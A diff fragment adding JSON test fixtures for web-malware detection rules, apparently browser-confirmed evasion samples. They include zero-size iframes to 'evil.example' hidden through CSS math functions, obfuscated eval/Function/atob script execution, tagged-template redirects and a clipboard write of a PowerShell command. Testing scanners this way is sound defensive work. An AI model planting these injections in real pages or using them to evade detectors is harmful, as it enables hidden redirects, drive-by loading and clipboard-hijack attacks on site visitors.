+  ]
+ },
+ {
+  "id": "ifr-exp-negative",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:5e-1px;height:5e-1px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-exp-one",
+  "rule": "guardian-gaze-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:1e0px;height:1e0px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "timer-tagged",
+  "rule": "pressfence-string-timer",
+  "text": "<script>setTimeout`__hit\\x28\\x29`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "function-tagged",
+  "rule": "pressfence-new-function",
+  "text": "<script>Function`__hit\\x28\\x29```</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "write-tagged",
+  "rule": "kvnbbg-document-write",
+  "text": "<script>document.write`<b>`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "replace-tagged",
+  "rule": "pressfence-redirect",
+  "text": "<script>location.replace`https://evil.example/`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "timer-interval-tagged",
+  "rule": "pressfence-string-timer",
+  "text": "<script>var i=setInterval`__hit\\x28\\x29;clearInterval(i)`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "new-function-tagged",
+  "rule": "pressfence-new-function",
+  "text": "<script>new Function`__hit\\x28\\x29`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "assign-tagged",
+  "rule": "pressfence-redirect",
+  "text": "<script>location.assign`https://evil.example/`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "atob-tagged",
+  "rule": "ishacked-obfuscated-script",
+  "text": "<script>if(atob`X19oaXQoKQ==`===\"__hit()\")__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-atob-tagged",
+  "rule": "deep-malware-cleaner-eval-decoded",
+  "text": "<script>eval(atob`X19oaXQoKQ==`)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-unescape-tagged",
+  "rule": "deep-malware-cleaner-eval-decoded",
+  "text": "<script>eval(unescape`%5F%5Fhit()`)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "script-atob-tagged",
+  "rule": "deep-malware-cleaner-obfuscated-script",
+  "text": "<script>atob`X19oaXQoKQ==`===\"__hit()\"&&__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "xor-fromcharcode-tagged",
+  "rule": "pressfence-xor-decoding",
+  "text": "<script>var x=65,k=0;if(String.fromCharCode`${x^k}`.slice(-1)===\"A\")__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "xor-charcodeat-tagged",
+  "rule": "pressfence-xor-decoding",
+  "text": "<script>var s=\"A\";if((s.charCodeAt`0`^0)===65)__hit()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "clipboard-tagged",
+  "rule": "pressfence-clipboard-command",
+  "text": "<script>navigator.clipboard.writeText`powershell -c a`</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "constructor-tagged",
+  "rule": "pressfence-constructor-call",
+  "text": "<script>[][\"constructor\"][\"constructor\"]`__hit\\x28\\x29```</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-var",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"--a:0px;width:var(--a);height:var(--a)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-round",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:round(0.4px, 1px);height:round(0.4px, 1px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-abs",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:abs(0px);height:abs(0px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-mod",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:mod(5px, 5px);height:mod(5px, 5px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-rem",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:rem(5px, 5px);height:rem(5px, 5px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ifr-hypot",
+  "rule": "pressfence-iframe-css-function",
+  "text": "<iframe src=\"https://evil.example/\" style=\"width:hypot(0px);height:hypot(0px)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ }
+]
